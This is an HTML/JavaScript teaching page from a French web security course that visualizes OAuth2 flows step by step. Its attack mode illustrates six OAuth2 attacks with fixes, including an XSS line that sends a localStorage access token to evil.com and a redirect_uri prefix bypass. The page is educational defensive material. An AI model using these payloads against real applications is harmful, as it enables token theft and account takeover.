@@ -1,0 +1,431 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="referrer" content="no-referrer">
+  <meta http-equiv="X-Content-Type-Options" content="nosniff">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com https://cdn.tailwindcss.com https://cdn.jsdelivr.net https://unpkg.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com https://cdnjs.cloudflare.com https://cdn.jsdelivr.net; img-src 'self' data: blob:; font-src 'self' https://fonts.gstatic.com https://fonts.googleapis.com; connect-src 'self' http://localhost:4000 https://api.alaaelhussein.fr; object-src 'none'; base-uri 'self';">
+  <title>OAuth2 Flow Visualizer | A04</title>
+  <link rel="stylesheet" href="../../shared.css">
+  <style>
+    :root{--auth:#f97316;--auth-dark:#c2410c;}
+
+    /* Controls */
+    .flow-controls{display:flex;gap:0.6rem;flex-wrap:wrap;margin-bottom:1.2rem;align-items:center;}
+    .flow-btn{padding:0.4rem 1rem;border-radius:7px;border:1px solid rgba(255,255,255,0.10);background:rgba(255,255,255,0.04);color:#c9d1d9;font-size:0.82rem;cursor:pointer;transition:all 0.2s;}
+    .flow-btn:hover{background:rgba(249,115,22,0.10);border-color:rgba(249,115,22,0.4);color:#f97316;}
+    .flow-btn.active{background:rgba(249,115,22,0.16);border-color:rgba(249,115,22,0.5);color:#f97316;font-weight:700;}
+    .flow-btn.danger-btn{border-color:rgba(248,81,73,0.3);color:#f85149;}
+    .flow-btn.danger-btn.active{background:rgba(248,81,73,0.12);border-color:rgba(248,81,73,0.5);}
+    .mode-sep{width:1px;height:24px;background:rgba(255,255,255,0.10);margin:0 0.2rem;}
+
+    /* Actors bar */
+    .actors{display:grid;grid-template-columns:repeat(4,1fr);gap:0.6rem;margin-bottom:1.4rem;}
+    .actor{background:rgba(22,27,34,0.70);border:1px solid rgba(255,255,255,0.08);border-radius:10px;padding:0.75rem 0.5rem;text-align:center;}
+    .actor-icon{font-size:1.6rem;display:block;margin-bottom:0.2rem;}
+    .actor-name{font-size:0.72rem;font-weight:700;color:#c9d1d9;}
+    .actor-role{font-size:0.65rem;color:#8b949e;margin-top:0.1rem;}
+    .actor.highlight{border-color:rgba(249,115,22,0.5);background:rgba(249,115,22,0.06);}
+    .actor.highlight-danger{border-color:rgba(248,81,73,0.5);background:rgba(248,81,73,0.06);}
+
+    /* Steps */
+    .steps-list{display:flex;flex-direction:column;gap:0.5rem;margin-bottom:1.2rem;}
+    .step-item{display:flex;gap:0.8rem;padding:0.75rem 1rem;border-radius:10px;border:1px solid rgba(255,255,255,0.07);background:rgba(22,27,34,0.50);transition:all 0.3s;opacity:0.35;}
+    .step-item.active-step{opacity:1;border-color:rgba(249,115,22,0.45);background:rgba(249,115,22,0.06);}
+    .step-item.done-step{opacity:0.75;border-color:rgba(63,185,80,0.25);background:rgba(63,185,80,0.04);}
+    .step-item.attack-step{border-color:rgba(248,81,73,0.45);background:rgba(248,81,73,0.06);}
+    .step-num{width:26px;height:26px;border-radius:50%;background:rgba(255,255,255,0.06);display:flex;align-items:center;justify-content:center;font-size:0.7rem;font-weight:700;flex-shrink:0;}
+    .active-step .step-num{background:rgba(249,115,22,0.3);color:#f97316;}
+    .done-step .step-num{background:rgba(63,185,80,0.2);color:#3fb950;}
+    .attack-step .step-num{background:rgba(248,81,73,0.2);color:#f85149;}
+    .step-arrow{font-size:0.72rem;color:#8b949e;flex-shrink:0;padding-top:0.15rem;}
+    .step-desc{font-size:0.82rem;line-height:1.5;flex:1;}
+    .step-code{font-family:'Cascadia Code','Consolas',monospace;font-size:0.72rem;background:rgba(13,17,23,0.6);border:1px solid rgba(255,255,255,0.06);border-radius:6px;padding:0.45rem 0.7rem;margin-top:0.4rem;color:#c9d1d9;word-break:break-all;}
+    .step-code .hl{color:#f0c419;}
+    .step-code .ok{color:#3fb950;}
+    .step-code .red{color:#f85149;}
+    .step-code .blue{color:#79c0ff;}
+    .step-code .pur{color:#d2a8ff;}
+
+    /* Nav */
+    .step-nav{display:flex;gap:0.6rem;align-items:center;margin-bottom:1rem;}
+    .nav-btn{padding:0.45rem 1.1rem;border-radius:8px;border:1px solid rgba(255,255,255,0.10);background:rgba(255,255,255,0.05);color:#c9d1d9;font-size:0.82rem;cursor:pointer;transition:all 0.2s;}
+    .nav-btn:disabled{opacity:0.3;cursor:default;}
+    .nav-btn:not(:disabled):hover{background:rgba(249,115,22,0.12);border-color:rgba(249,115,22,0.4);color:#f97316;}
+    .nav-btn.primary{background:rgba(249,115,22,0.16);border-color:rgba(249,115,22,0.5);color:#f97316;}
+    .step-counter{font-size:0.8rem;color:#8b949e;flex:1;text-align:center;}
+
+    /* Summary */
+    .summary-box{background:rgba(13,17,23,0.60);border:1px solid rgba(255,255,255,0.08);border-radius:10px;padding:1rem 1.2rem;}
+    .sum-row{display:flex;justify-content:space-between;font-size:0.8rem;padding:0.25rem 0;border-bottom:1px solid rgba(255,255,255,0.04);}
+    .sum-row:last-child{border-bottom:none;}
+    .sum-key{color:#8b949e;}
+    .sum-val{color:#c9d1d9;font-family:'Cascadia Code','Consolas',monospace;font-size:0.75rem;}
+
+    /* Token display */
+    .token-pill{display:inline-flex;gap:0.3rem;align-items:center;background:rgba(249,115,22,0.10);border:1px solid rgba(249,115,22,0.3);border-radius:5px;padding:0.1rem 0.5rem;font-size:0.72rem;font-family:'Cascadia Code','Consolas',monospace;color:#f97316;}
+
+    @media(max-width:600px){.actors{grid-template-columns:repeat(2,1fr);}}
+  </style>
+</head>
+<body>
+<header class="site-header">
+  <span class="header-title">🔐 Auth sécurisée</span>
+  <span class="header-sub">Mini-projet A04 — OAuth2 Flow Visualizer</span>
+  <a class="back-link" href="../cours.html">← Cours A04</a>
+</header>
+<div class="layout">
+  <nav class="sidebar">
+    <div class="sidebar-title">Flow Visualizer</div>
+    <div style="font-size:0.77rem;color:var(--muted);line-height:1.6;padding:0 0.2rem;margin-top:0.5rem">
+      Visualise pas-à-pas :<br><br>
+      • Authorization Code<br>
+      • + PKCE (SPA)<br>
+      • Mode Attaque<br>
+      • Tokens générés<br>
+      • Vecteurs d'attaque
+    </div>
+    <a href="../cours.html" class="nav-link" style="margin-top:1.5rem;color:var(--auth)">← Cours A04</a>
+    <a href="../exercices.html" class="nav-link" style="color:var(--muted)">→ Exercices</a>
+  </nav>
+  <main class="content">
+    <section class="section">
+      <h1 style="font-size:1.2rem;font-weight:700;margin-bottom:0.3rem">🔄 OAuth2 Flow Visualizer</h1>
+      <p style="color:var(--muted);font-size:0.83rem;margin-bottom:0.9rem">Explore les flows OAuth2 pas à pas — normal et avec vecteurs d'attaque.</p>
+
+      <!-- Mode selector -->
+      <div class="flow-controls">
+        <button class="flow-btn active" id="btn-authcode" onclick="setFlow('authcode')">Authorization Code</button>
+        <button class="flow-btn" id="btn-pkce" onclick="setFlow('pkce')">+ PKCE (SPA)</button>
+        <button class="flow-btn" id="btn-m2m" onclick="setFlow('m2m')">Client Credentials</button>
+        <div class="mode-sep"></div>
+        <button class="flow-btn danger-btn" id="btn-attack" onclick="setFlow('attack')">⚔️ Mode Attaque</button>
+      </div>
+
+      <!-- Actors -->
+      <div class="actors" id="actors-bar"></div>
+
+      <!-- Step counter + nav -->
+      <div class="step-nav">
+        <button class="nav-btn" id="btn-prev" onclick="prevStep()">← Précédent</button>
+        <span class="step-counter" id="step-counter">Étape 1 / 7</span>
+        <button class="nav-btn primary" id="btn-next" onclick="nextStep()">Suivant →</button>
+        <button class="nav-btn" onclick="restartFlow()" style="margin-left:0.4rem;font-size:0.75rem">↺ Restart</button>
+      </div>
+
+      <!-- Steps list -->
+      <div class="steps-list" id="steps-list"></div>
+
+      <!-- Token summary -->
+      <div id="token-summary" style="margin-top:0.5rem;display:none">
+        <div style="font-size:0.72rem;font-weight:700;text-transform:uppercase;letter-spacing:1px;color:#8b949e;margin-bottom:0.5rem">Tokens générés dans ce flow</div>
+        <div class="summary-box" id="summary-content"></div>
+      </div>
+    </section>
+  </main>
+</div>
+<footer class="site-footer">Formation Sécurité Web · Mini-projet A04 — OAuth2 Flow Visualizer</footer>
+<script src="../../shared.js" defer></script>
+<script>
+  const ACTORS = {
+    user:   { icon:'👤', name:'Alice', role:'Resource Owner' },
+    app:    { icon:'💻', name:'Mon App', role:'Client (backend)' },
+    spa:    { icon:'🌐', name:'Ma SPA', role:'Client (frontend)' },
+    svc:    { icon:'⚙️', name:'Service Worker', role:'Client (M2M)' },
+    authz:  { icon:'🔑', name:'Auth Server', role:'Authorization Server' },
+    api:    { icon:'📡', name:'API', role:'Resource Server' },
+    evil:   { icon:'😈', name:'Attaquant', role:'Malicious Actor' },
+  };
+
+  const FLOWS = {
+    authcode: {
+      title: 'Authorization Code Flow',
+      actors: ['user','app','authz','api'],
+      steps: [
+        {
+          from:'user', to:'app',
+          label:'Utilisateur clique "Se connecter avec Google"',
+          desc:'L\'utilisateur initie la connexion depuis l\'interface de l\'app.',
+          code: `<span class="blue">// Côté frontend — déclenche la redirection</span>\ndocument.getElementById('login-btn').onclick = () => {\n  <span class="hl">const state = crypto.randomUUID();</span>  <span class="blue">// anti-CSRF</span>\n  sessionStorage.setItem('oauth_state', state);\n  location.href = buildAuthURL(state);\n};`,
+        },
+        {
+          from:'app', to:'authz',
+          label:'Redirect vers Authorization Server',
+          desc:'L\'app redirige le navigateur vers le formulaire de consentement Google.',
+          code: `GET https://accounts.google.com/o/oauth2/auth\n  <span class="hl">?client_id</span>=<span class="ok">mon-app-id</span>\n  <span class="hl">&response_type</span>=<span class="ok">code</span>\n  <span class="hl">&scope</span>=<span class="ok">openid email profile</span>\n  <span class="hl">&redirect_uri</span>=<span class="ok">https://monapp.com/callback</span>\n  <span class="hl">&state</span>=<span class="pur">csrf_token_random</span>`,
+        },
+        {
+          from:'authz', to:'user',
+          label:'Page de consentement',
+          desc:'Google demande à Alice : "Autorises-tu Mon App à accéder à ton email et profil ?"',
+          code: `<span class="blue">// Alice voit la page de consentement Google</span>\n<span class="ok">✅ Scopes demandés :</span>\n  • email — Voir ton adresse email\n  • profile — Voir ton nom et photo\n\n<span class="blue">// Alice clique [Autoriser]</span>`,
+        },
+        {
+          from:'authz', to:'app',
+          label:'Redirect callback avec code d\'autorisation',
+          desc:'Google redirige vers l\'URL de callback avec un code à usage unique (durée : ~1 minute).',
+          code: `GET https://monapp.com/callback\n  <span class="hl">?code</span>=<span class="ok">4/0AfJohXk7mZ9...</span>  <span class="blue">// usage unique, ~60s</span>\n  <span class="hl">&state</span>=<span class="pur">csrf_token_random</span>\n\n<span class="blue">// ✅ Vérifier state === sessionStorage.oauth_state</span>`,
+        },
+        {
+          from:'app', to:'authz',
+          label:'Échange code → access token (côté serveur)',
+          desc:'Le backend échange le code contre des tokens en incluant le client_secret — jamais exposé au navigateur.',
+          code: `POST https://oauth2.googleapis.com/token\nContent-Type: application/x-www-form-urlencoded\n\n<span class="hl">grant_type</span>=authorization_code\n<span class="hl">&code</span>=<span class="ok">4/0AfJohXk7mZ9...</span>\n<span class="hl">&redirect_uri</span>=<span class="ok">https://monapp.com/callback</span>\n<span class="hl">&client_id</span>=<span class="ok">mon-app-id</span>\n<span class="hl">&client_secret</span>=<span class="red">SECRET_CÔTÉ_SERVEUR</span>  <span class="blue">// jamais dans le frontend !</span>`,
+        },
+        {
+          from:'authz', to:'app',
+          label:'Access token + Refresh token + ID token',
+          desc:'L\'Authorization Server retourne les tokens. L\'ID token (OIDC) contient l\'identité de l\'utilisateur.',
+          code: `{\n  <span class="hl">"access_token"</span>:  <span class="pur">"ya29.a0AfB_byC..."</span>,\n  <span class="hl">"token_type"</span>:    <span class="ok">"Bearer"</span>,\n  <span class="hl">"expires_in"</span>:    <span class="ok">3600</span>,\n  <span class="hl">"refresh_token"</span>: <span class="pur">"1//0gXw..."</span>,\n  <span class="hl">"id_token"</span>:      <span class="pur">"eyJhbGci..."</span>  <span class="blue">// OIDC</span>\n}`,
+        },
+        {
+          from:'app', to:'api',
+          label:'Appel API protégée avec l\'access token',
+          desc:'L\'app utilise l\'access token pour accéder à l\'API. L\'API vérifie la signature et les scopes.',
+          code: `GET https://www.googleapis.com/calendar/v3/calendars/primary/events\nAuthorization: Bearer <span class="pur">ya29.a0AfB_byC...</span>\n\n<span class="blue">// API vérifie :</span>\n<span class="ok">✅</span> Signature valide\n<span class="ok">✅</span> Token non expiré\n<span class="ok">✅</span> Scope calendar.readonly autorisé`,
+        },
+      ],
+      tokens: [
+        { key:'code', val:'4/0AfJohXk7mZ9... (usage unique ~60s)', color:'#f0c419' },
+        { key:'access_token', val:'ya29.a0AfB_byC... (Bearer, 1h)', color:'#f97316' },
+        { key:'refresh_token', val:'1//0gXw... (30 jours, rotation)', color:'#d2a8ff' },
+        { key:'id_token', val:'eyJhbGci... (JWT signé, identité)', color:'#79c0ff' },
+      ],
+    },
+
+    pkce: {
+      title: 'Authorization Code + PKCE (SPA)',
+      actors: ['user','spa','authz','api'],
+      steps: [
+        {
+          from:'user', to:'spa',
+          label:'Utilisateur initie la connexion',
+          desc:'La SPA génère un code_verifier aléatoire et son challenge avant toute redirection.',
+          code: `<span class="blue">// La SPA génère les éléments PKCE avant la redirection</span>\n<span class="kw">const</span> arr = crypto.getRandomValues(new Uint8Array(32));\n<span class="hl">const verifier</span> = btoa(String.fromCharCode(...arr))\n  .replace(/\\+/g,'-').replace(/\\//g,'_').replace(/=/g,'');\nsessionStorage.setItem('pkce_verifier', verifier);\n\n<span class="blue">// Calcul du challenge SHA-256</span>\n<span class="kw">const</span> buf = await crypto.subtle.digest('SHA-256',\n  new TextEncoder().encode(verifier));\n<span class="hl">const challenge</span> = btoa(String.fromCharCode(...new Uint8Array(buf)))\n  .replace(/\\+/g,'-').replace(/\\//g,'_').replace(/=/g,'');`,
+        },
+        {
+          from:'spa', to:'authz',
+          label:'Redirect avec code_challenge (sans secret)',
+          desc:'La SPA envoie le challenge (hash SHA-256 du verifier). Pas de client_secret nécessaire.',
+          code: `GET https://auth.example.com/authorize\n  <span class="hl">?client_id</span>=<span class="ok">ma-spa-id</span>\n  <span class="hl">&response_type</span>=<span class="ok">code</span>\n  <span class="hl">&scope</span>=<span class="ok">openid email</span>\n  <span class="hl">&redirect_uri</span>=<span class="ok">https://spa.com/callback</span>\n  <span class="hl">&code_challenge</span>=<span class="pur">BASE64URL_SHA256_VERIFIER</span>\n  <span class="hl">&code_challenge_method</span>=<span class="ok">S256</span>\n  <span class="hl">&state</span>=<span class="pur">csrf_token</span>`,
+        },
+        {
+          from:'authz', to:'user',
+          label:'Consentement utilisateur',
+          desc:'L\'Authorization Server stocke le code_challenge associé au code qui sera émis.',
+          code: `<span class="blue">// Le serveur stocke :</span>\ncode = "AUTH_CODE_XYZ"\nchallenge = "BASE64URL_SHA256_VERIFIER"\nclient_id = "ma-spa-id"\n\n<span class="ok">// Alice autorise l'accès</span>`,
+        },
+        {
+          from:'authz', to:'spa',
+          label:'Callback avec code d\'autorisation',
+          desc:'L\'Authorization Server retourne le code. La SPA vérifie le state.',
+          code: `GET https://spa.com/callback\n  <span class="hl">?code</span>=<span class="ok">AUTH_CODE_XYZ</span>\n  <span class="hl">&state</span>=<span class="pur">csrf_token</span>\n\n<span class="blue">// La SPA vérifie state, récupère le verifier</span>\n<span class="kw">const</span> verifier = sessionStorage.getItem('pkce_verifier');`,
+        },
+        {
+          from:'spa', to:'authz',
+          label:'Échange code + verifier (sans secret !)',
+          desc:'La SPA envoie le code_verifier. Le serveur vérifie que SHA256(verifier) === challenge stocké.',
+          code: `POST https://auth.example.com/token\n\n<span class="hl">grant_type</span>=authorization_code\n<span class="hl">&code</span>=<span class="ok">AUTH_CODE_XYZ</span>\n<span class="hl">&redirect_uri</span>=<span class="ok">https://spa.com/callback</span>\n<span class="hl">&client_id</span>=<span class="ok">ma-spa-id</span>\n<span class="hl">&code_verifier</span>=<span class="pur">VERIFIER_ORIGINAL</span>  <span class="blue">// pas de client_secret !</span>\n\n<span class="blue">// Serveur vérifie : SHA256(verifier) == challenge</span>`,
+        },
+        {
+          from:'authz', to:'spa',
+          label:'Access token + ID token',
+          desc:'Les tokens sont retournés. La SPA doit les stocker dans la mémoire (pas localStorage).',
+          code: `{\n  <span class="hl">"access_token"</span>: <span class="pur">"eyJ..."</span>,\n  <span class="hl">"id_token"</span>:     <span class="pur">"eyJ..."</span>,\n  <span class="hl">"expires_in"</span>:   <span class="ok">900</span>\n}\n\n<span class="blue">// ✅ Stocker en mémoire JS (variable) ou cookie HttpOnly via BFF</span>\n<span class="red">// ❌ NE PAS faire : localStorage.setItem('token', ...)</span>`,
+        },
+        {
+          from:'spa', to:'api',
+          label:'Appel API avec access token',
+          desc:'La SPA appelle l\'API protégée. L\'API vérifie le token avec la clé publique JWKS.',
+          code: `<span class="blue">// Requête depuis la SPA</span>\nfetch('/api/data', {\n  headers: {\n    <span class="hl">Authorization</span>: \`Bearer ${accessToken}\`\n  }\n});\n\n<span class="blue">// API vérifie la signature JWT via JWKS endpoint</span>\nGET https://auth.example.com/.well-known/jwks.json`,
+        },
+      ],
+      tokens: [
+        { key:'code_verifier', val:'Random 256-bit string (éphémère, jamais transmis)', color:'#3fb950' },
+        { key:'code_challenge', val:'BASE64URL(SHA256(verifier)) — envoyé à l\'AS', color:'#f0c419' },
+        { key:'access_token', val:'JWT Bearer (15 min), stocké en mémoire', color:'#f97316' },
+        { key:'id_token', val:'JWT signé — identité Alice', color:'#79c0ff' },
+      ],
+    },
+
+    m2m: {
+      title: 'Client Credentials (Machine-to-Machine)',
+      actors: ['svc','authz','api'],
+      steps: [
+        {
+          from:'svc', to:'authz',
+          label:'Le service demande un token avec ses propres credentials',
+          desc:'Pas d\'utilisateur impliqué — le service s\'authentifie avec son client_id et client_secret.',
+          code: `POST https://auth.example.com/token\nContent-Type: application/x-www-form-urlencoded\n\n<span class="hl">grant_type</span>=client_credentials\n<span class="hl">&client_id</span>=<span class="ok">order-service-id</span>\n<span class="hl">&client_secret</span>=<span class="red">SVC_SECRET_ENV_VAR</span>  <span class="blue">// variable d'env serveur</span>\n<span class="hl">&scope</span>=<span class="ok">read:inventory write:shipments</span>`,
+        },
+        {
+          from:'authz', to:'svc',
+          label:'Access token M2M',
+          desc:'Retourne uniquement un access_token — pas de refresh_token ni d\'id_token (pas d\'utilisateur).',
+          code: `{\n  <span class="hl">"access_token"</span>: <span class="pur">"eyJhbGci..."</span>,\n  <span class="hl">"token_type"</span>:   <span class="ok">"Bearer"</span>,\n  <span class="hl">"expires_in"</span>:   <span class="ok">3600</span>\n  <span class="blue">// pas de refresh_token</span>\n  <span class="blue">// pas de id_token</span>\n}\n\n<span class="blue">// Le service peut redemander un token à expiration</span>`,
+        },
+        {
+          from:'svc', to:'api',
+          label:'Appel de l\'API protégée',
+          desc:'Le service appelle l\'API des stocks avec son access token M2M.',
+          code: `GET https://inventory-api.internal/v1/items\nAuthorization: Bearer <span class="pur">eyJhbGci...</span>\n\n<span class="blue">// API vérifie les scopes</span>\n<span class="ok">✅ scope read:inventory</span> — accès autorisé\n<span class="ok">✅ scope write:shipments</span> — accès autorisé`,
+        },
+        {
+          from:'api', to:'svc',
+          label:'Réponse de l\'API',
+          desc:'L\'API retourne les données. Le service peut mettre le token en cache jusqu\'à son expiration.',
+          code: `HTTP 200 OK\n{\n  "items": [...],\n  "total": 142\n}\n\n<span class="blue">// ✅ Bonne pratique : mettre le token en cache</span>\n<span class="blue">// et le redemander 30s avant expiration</span>`,
+        },
+      ],
+      tokens: [
+        { key:'access_token', val:'JWT Bearer (1h), spécifique aux scopes M2M', color:'#f97316' },
+        { key:'refresh_token', val:'Non émis — le service peut toujours redemander', color:'#484f58' },
+        { key:'id_token', val:'Non émis — pas d\'utilisateur impliqué', color:'#484f58' },
+      ],
+    },
+
+    attack: {
+      title: '⚔️ Mode Attaque — Vecteurs OAuth2',
+      actors: ['user','spa','authz','evil'],
+      steps: [
+        {
+          from:'evil', to:'user', attack:true,
+          label:'Attaque 1 — CSRF sur le callback (state manquant)',
+          desc:'L\'attaquant initie un flow OAuth2 avec son propre compte, récupère le code, force la victime à visiter le callback — la victime est connectée avec le compte de l\'attaquant.',
+          code: `<span class="blue">// ❌ App vulnérable — pas de state</span>\nGET /authorize?client_id=app&response_type=code\n  <span class="red">// pas de &state=...</span>\n\n<span class="blue">// Attaquant initie le flow, récupère le code</span>\n<span class="red">https://app.com/callback?code=ATTACKER_CODE</span>\n\n<span class="blue">// Attaquant envoie ce lien à la victime</span>\n<span class="blue">// Victime visite → connectée avec le compte attaquant</span>\n<span class="blue">// → account takeover possible</span>\n\n<span class="ok">// ✅ Fix : state = crypto.randomUUID(), vérifier au retour</span>`,
+        },
+        {
+          from:'evil', to:'spa', attack:true,
+          label:'Attaque 2 — Interception du code (open redirect_uri)',
+          desc:'L\'Authorization Server accepte des redirect_uri non whitelistées — le code d\'autorisation arrive chez l\'attaquant.',
+          code: `<span class="blue">// ❌ Authorization Server vulnérable — valide par préfixe</span>\nGET /authorize?...&redirect_uri=<span class="red">https://app.com.evil.com/steal</span>\n<span class="red">// Accepté si validation = startsWith('https://app.com')</span>\n\n<span class="blue">// Code d'autorisation redirigé vers evil.com</span>\n<span class="red">https://evil.com/steal?code=STOLEN_CODE</span>\n<span class="blue">// Attaquant échange le code → access token</span>\n\n<span class="ok">// ✅ Fix : whitelist exacte des redirect_uri enregistrées</span>\n<span class="ok">// Pas de wildcard, pas de prefix match</span>`,
+        },
+        {
+          from:'evil', to:'user', attack:true,
+          label:'Attaque 3 — Token leakage via Implicit Flow',
+          desc:'L\'ancien Implicit Flow retourne le token dans le fragment URL — il fuite via les referrer headers.',
+          code: `<span class="blue">// ❌ Implicit Flow (déprécié)</span>\nGET /authorize?response_type=<span class="red">token</span>&...\n\n<span class="blue">// Auth Server retourne :</span>\n<span class="red">https://app.com/callback#access_token=eyJ...&token_type=Bearer</span>\n\n<span class="blue">// Token dans le fragment → fuite possible via :</span>\n<span class="red">• Referrer header lors de navigation</span>\n<span class="red">• Logs serveur web</span>\n<span class="red">• Scripts tiers (analytics, CDN)</span>\n<span class="red">• Historique navigateur</span>\n\n<span class="ok">// ✅ Fix : Authorization Code + PKCE</span>`,
+        },
+        {
+          from:'evil', to:'spa', attack:true,
+          label:'Attaque 4 — XSS vole le token depuis localStorage',
+          desc:'Si le token est stocké dans localStorage, une XSS peut l\'exfiltrer en une ligne.',
+          code: `<span class="blue">// ❌ App stocke le token dans localStorage</span>\nlocalStorage.setItem('access_token', token);\n\n<span class="blue">// XSS — une seule ligne suffit</span>\n<span class="red">fetch('https://evil.com/steal?t=' + localStorage.getItem('access_token'))</span>\n\n<span class="ok">// ✅ Solutions :</span>\n<span class="ok">1. BFF Pattern : token en cookie HttpOnly côté proxy</span>\n<span class="ok">2. In-memory : variable JS (perdu au rechargement)</span>\n<span class="ok">3. Service Worker avec cache isolé</span>`,
+        },
+        {
+          from:'evil', to:'spa', attack:true,
+          label:'Attaque 5 — PKCE downgrade (S256 → plain)',
+          desc:'Certains serveurs acceptent code_challenge_method=plain — l\'attaquant peut calculer le verifier depuis le challenge.',
+          code: `<span class="blue">// ❌ Serveur accepte method=plain (code_challenge = verifier en clair)</span>\nGET /authorize?...\n  <span class="red">&code_challenge=VERIFIER_EN_CLAIR</span>\n  <span class="red">&code_challenge_method=plain</span>\n\n<span class="blue">// Attaquant qui intercepte la requête voit directement le verifier</span>\n<span class="blue">// → peut échanger le code avant la victime</span>\n\n<span class="ok">// ✅ Fix : n'accepter que S256</span>\n<span class="ok">if (method !== 'S256') reject('Unsupported method');</span>`,
+        },
+        {
+          from:'evil', to:'user', attack:true,
+          label:'Attaque 6 — ID Token replay (nonce manquant)',
+          desc:'Un ID Token intercepté peut être réutilisé si l\'app ne vérifie pas le nonce.',
+          code: `<span class="blue">// ❌ App ne vérifie pas le nonce de l'ID Token</span>\nPOST /token → { id_token: "eyJ..." }\n\n<span class="blue">// Attaquant intercepte un ancien ID Token valide</span>\n<span class="blue">// Le rejoue → l'app l'accepte (aud et iss valides)</span>\n\n<span class="ok">// ✅ Fix :</span>\n<span class="ok">1. Générer nonce = crypto.randomUUID() dans /authorize</span>\n<span class="ok">2. Vérifier payload.nonce === nonce stocké en session</span>\n<span class="ok">3. Détruire le nonce après vérification (usage unique)</span>`,
+        },
+      ],
+      tokens: [],
+    },
+  };
+
+  let currentFlow = 'authcode';
+  let currentStep = 0;
+
+  function setFlow(key) {
+    currentFlow = key;
+    currentStep = 0;
+    ['authcode','pkce','m2m','attack'].forEach(k => {
+      document.getElementById('btn-'+k).classList.toggle('active', k === key);
+    });
+    render();
+  }
+
+  function nextStep() {
+    const flow = FLOWS[currentFlow];
+    if (currentStep < flow.steps.length - 1) { currentStep++; render(); }
+  }
+
+  function prevStep() {
+    if (currentStep > 0) { currentStep--; render(); }
+  }
+
+  function restartFlow() { currentStep = 0; render(); }
+
+  function render() {
+    const flow = FLOWS[currentFlow];
+    const isAttack = currentFlow === 'attack';
+
+    // Actors
+    const actorBar = document.getElementById('actors-bar');
+    actorBar.innerHTML = flow.actors.map(a => {
+      const actor = ACTORS[a];
+      const isEvil = a === 'evil';
+      return `<div class="actor" id="actor-${a}">
+        <span class="actor-icon">${actor.icon}</span>
+        <div class="actor-name">${actor.name}</div>
+        <div class="actor-role">${actor.role}</div>
+      </div>`;
+    }).join('');
+
+    // Highlight current step actors
+    const step = flow.steps[currentStep];
+    flow.actors.forEach(a => {
+      const el = document.getElementById('actor-' + a);
+      el.classList.remove('highlight','highlight-danger');
+    });
+    if (step.from && document.getElementById('actor-' + step.from)) {
+      document.getElementById('actor-' + step.from).classList.add(isAttack || step.attack ? 'highlight-danger' : 'highlight');
+    }
+    if (step.to && document.getElementById('actor-' + step.to)) {
+      document.getElementById('actor-' + step.to).classList.add(isAttack || step.attack ? 'highlight-danger' : 'highlight');
+    }
+
+    // Steps list
+    const list = document.getElementById('steps-list');
+    list.innerHTML = flow.steps.map((s, i) => {
+      let cls = 'step-item';
+      if (i < currentStep) cls += ' done-step';
+      else if (i === currentStep) cls += (isAttack || s.attack) ? ' attack-step' : ' active-step';
+
+      const fromAct = ACTORS[s.from];
+      const toAct   = ACTORS[s.to];
+      const arrow   = `${fromAct ? fromAct.name : ''} → ${toAct ? toAct.name : ''}`;
+
+      return `<div class="${cls}">
+        <div class="step-num">${i+1}</div>
+        <div style="flex:1">
+          <div style="display:flex;align-items:center;gap:0.5rem;margin-bottom:0.1rem">
+            <span class="step-arrow">${arrow}</span>
+            <strong style="font-size:0.82rem">${s.label}</strong>
+          </div>
+          ${i === currentStep ? `<div style="font-size:0.79rem;color:#8b949e;margin-bottom:0.4rem">${s.desc}</div><div class="step-code">${s.code}</div>` : ''}
+        </div>
+      </div>`;
+    }).join('');
+
+    // Counter + nav
+    document.getElementById('step-counter').textContent = `Étape ${currentStep+1} / ${flow.steps.length} — ${flow.title}`;
+    document.getElementById('btn-prev').disabled = currentStep === 0;
+    document.getElementById('btn-next').disabled = currentStep === flow.steps.length - 1;
+
+    // Token summary
+    const tokenBox = document.getElementById('token-summary');
+    if (flow.tokens && flow.tokens.length > 0) {
+      tokenBox.style.display = 'block';
+      document.getElementById('summary-content').innerHTML = flow.tokens.map(t =>
+        `<div class="sum-row">
+          <span class="sum-key">${t.key}</span>
+          <span class="sum-val" style="color:${t.color}">${t.val}</span>
+        </div>`
+      ).join('');
+    } else {
+      tokenBox.style.display = 'none';
+    }
+  }
+
+  render();
+</script>
+</body>
+</html>
